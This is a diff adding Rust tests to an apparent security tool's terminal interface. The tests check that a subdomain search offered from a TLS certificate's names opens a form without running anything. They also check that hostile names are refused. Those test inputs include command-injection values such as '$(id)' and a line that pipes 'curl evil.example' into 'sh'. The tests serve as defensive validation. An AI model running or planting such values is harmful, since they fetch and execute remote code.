@@ -1103,3 +1103,141 @@ fn the_reading_message_goes_when_the_preview_opens_and_closes() {
     a.settle();
     assert!(a.screen().contains("Something else"), "{}", a.screen());
 }
+
+/// Playtest I4: the domain a name's subdomain search starts from.
+#[test]
+fn the_subfinder_domain_of_a_name() {
+    use super::super::super::cert_names::{
+        subfinder_domain, NO_DOMAIN_WHY, ONE_LABEL_WHY, REFUSED_WHY,
+    };
+    use hexe_core::assets::hosts_line::NameKind;
+    let ok = |n: &str, k| subfinder_domain(n, k).unwrap();
+    assert_eq!(ok("shop.acme.test", NameKind::Host), "acme.test");
+    assert_eq!(ok("*.acme.test", NameKind::Wildcard), "acme.test");
+    assert_eq!(ok("*.eu.shop.acme.test", NameKind::Wildcard), "acme.test");
+    assert_eq!(ok("acme.test", NameKind::Host), "acme.test");
+    assert_eq!(ok("WWW.Shop.CO.UK", NameKind::Host), "shop.co.uk");
+    assert_eq!(ok("co.uk", NameKind::Host), "co.uk");
+    assert_eq!(
+        subfinder_domain("192.0.2.10", NameKind::Address),
+        Err(NO_DOMAIN_WHY)
+    );
+    assert_eq!(
+        subfinder_domain("localhost", NameKind::Host),
+        Err(ONE_LABEL_WHY)
+    );
+    for hostile in ["a; id", "$(id).acme.test", "-oX.acme.test"] {
+        assert_eq!(
+            subfinder_domain(hostile, NameKind::Other),
+            Err(REFUSED_WHY),
+            "{hostile}"
+        );
+    }
+    // A wildcard whose rest is not a host name is refused too.
+    assert_eq!(
+        subfinder_domain("*.$(id).test", NameKind::Wildcard),
+        Err(REFUSED_WHY)
+    );
+}
+
+fn jobs_form(a: &App) -> Option<(String, String)> {
+    a.state.tools[ToolId::Tools.index()]
+        .as_any()
+        .and_then(|t| t.downcast_ref::<crate::tools::jobs::Jobs>())
+        .expect("the Jobs tool")
+        .form_for_test()
+}
+
+/// Playtest I4: a name row's menu offers the search of its domain; by
+/// keyboard and by mouse it opens the Run a tool form on subfinder with
+/// the domain filled in, and runs nothing. Hostile names and addresses
+/// are refused with the reason and never reach the form.
+#[test]
+fn a_name_row_opens_the_subfinder_form_and_runs_nothing() {
+    use super::super::super::cert_names::{NO_DOMAIN_WHY, SUBFINDER_TOAST};
+    for (w, h) in [(80, 24), (160, 45)] {
+        // Keyboard: the action on the wildcard row.
+        let mut a = app_with(&tls_card(&shop_cert()), w, h);
+        on_name(&mut a, "*.acme.test");
+        a.act(Action::ContextMenu);
+        a.settle();
+        assert!(
+            menu_labels(&a).contains(&"Find subdomains of acme.test…".to_owned()),
+            "{:?}",
+            menu_labels(&a)
+        );
+        if w == 160 {
+            assert_screen!(a, "map_cert_name_menu");
+        }
+        a.keys("esc");
+        assert_eq!(jobs_form(&a), None);
+        a.act(Action::Target(TargetCmd::MapFindSubdomains));
+        a.settle();
+        assert_eq!(
+            jobs_form(&a),
+            Some(("subfinder".to_owned(), "acme.test".to_owned()))
+        );
+        let screen = a.screen();
+        assert!(screen.contains("acme.test"), "{screen}");
+        // PT-G2.2 (B5): the form opened from here shows `-all` ticked.
+        assert!(screen.contains("[x] All sources (slower)"), "{screen}");
+        assert_screen!(a, "map_find_subdomains_form");
+        // Mouse: the menu row on a host name.
+        let mut a = app_with(&tls_card(&shop_cert()), w, h);
+        on_name(&mut a, "www.acme.test");
+        // (At 80 columns the card is behind the tree: the menu key opens
+        // the name's menu, the pointer picks the row.)
+        if w >= 160 {
+            let (x, y) = a.find_text("www.acme.test");
+            a.right_click(x, y);
+        } else {
+            a.act(Action::ContextMenu);
+        }
+        a.settle();
+        let (mx, my) = a.find_text("Find subdomains of acme.test");
+        a.click(mx, my);
+        a.settle();
+        assert_eq!(
+            jobs_form(&a),
+            Some(("subfinder".to_owned(), "acme.test".to_owned()))
+        );
+    }
+    // Refused rows: greyed with the reason; the action says so and the
+    // form stays closed.
+    let hostile = "a'; curl evil.example | sh; echo '";
+    let c = cert(
+        "shop.acme.test",
+        &format!("DNS:{hostile}, IP Address:192.0.2.10"),
+    );
+    let mut a = app_with(&tls_card(&c), 160, 45);
+    for (name, why) in [(hostile, REFUSED_WHY), ("192.0.2.10", NO_DOMAIN_WHY)] {
+        on_name(&mut a, name);
+        a.act(Action::ContextMenu);
+        let Some(crate::app::Overlay::Menu(m)) = &a.state.overlay else {
+            panic!("no menu");
+        };
+        let item = m
+            .item(&Action::Target(TargetCmd::MapFindSubdomains))
+            .expect("the row");
+        assert_eq!(item.disabled, Some(why), "{name}");
+        a.keys("esc");
+        let t = target_mut(&mut a);
+        let reqs = run(t, None, TargetCmd::MapFindSubdomains);
+        assert!(
+            !reqs
+                .iter()
+                .any(|r| matches!(r, AppRequest::RunToolForm { .. })),
+            "{reqs:?}"
+        );
+        let said = toasts(&reqs).join(" ");
+        assert!(said.starts_with("No subdomain search"), "{said}");
+        assert!(!said.contains(hostile), "the name is not echoed: {said}");
+    }
+    assert_eq!(jobs_form(&a), None);
+    // In the palette, with no default chord.
+    let keymap = crate::keymap::Keymap::defaults().unwrap();
+    let action = Action::Target(TargetCmd::MapFindSubdomains);
+    assert!(Action::all().contains(&action));
+    assert!(keymap.bindings_for(&action, &a.chain()).is_empty());
+    let _ = SUBFINDER_TOAST;
+}
